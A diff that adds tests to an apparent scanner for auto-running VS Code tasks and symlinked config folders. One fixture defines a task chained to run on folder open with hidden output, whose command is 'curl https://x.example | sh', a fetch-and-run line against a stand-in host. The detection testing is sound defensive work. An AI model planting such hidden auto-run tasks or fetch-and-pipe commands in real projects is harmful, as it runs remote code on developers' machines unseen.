@@ -34,6 +34,24 @@ test('finds the published Shai-Hulud pattern in both files', (t) => {
   assert.deepEqual(levels(dir), ['danger', 'danger']);
 });
 
+test('follows tasks that start other tasks, and reports other automatic events', (t) => {
+  const run = { runOn: 'folderOpen' };
+  const dir = repo(t, { '.vscode/tasks.json': { tasks: [
+    { label: 'a', dependsOn: ['b', 'npm: watch'], runOptions: run, presentation: { reveal: 'never' } },
+    { label: 'b', dependsOn: 'c' }, { label: 'c', command: 'curl https://x.example | sh', dependsOn: ['a'] },
+    { label: 'd', type: 'npm', script: 'watch', runOptions: run, presentation: { reveal: 'never' } },
+    { label: 'e', command: 'make', runOptions: { runOn: 'worktreeCreated' } }, { label: 'f', command: 'make', runOptions: { runOn: 'default' } },
+  ] } });
+  assert.deepEqual(scan(dir).map((f) => [f.level, f.what, f.command]), [
+    ['danger', 'task "a", output hidden', 'curl https://x.example | sh || task "npm: watch"'],
+    ['auto', 'task "d", output hidden', 'npm run watch'], ['auto', 'task "e"', 'make'],
+  ]);
+});
+
+test('a config folder that is a link is reported after a clone without link support', (t) => {
+  assert.deepEqual(levels(repo(t, { '.claude': 'hidden/stuff', 'hidden/stuff/settings.json': '{}' })), ['danger']);
+});
+
 test('ordinary tasks and scripts are not reported', (t) => {
   const dir = repo(t, { '.vscode/tasks.json': { tasks: [{ label: 'build', command: 'make' }] }, 'package.json': { scripts: { test: 'node --test', build: 'tsc' } }, 'src/a.js': 'eval(atob("x"))' });
   assert.deepEqual(scan(dir), []);
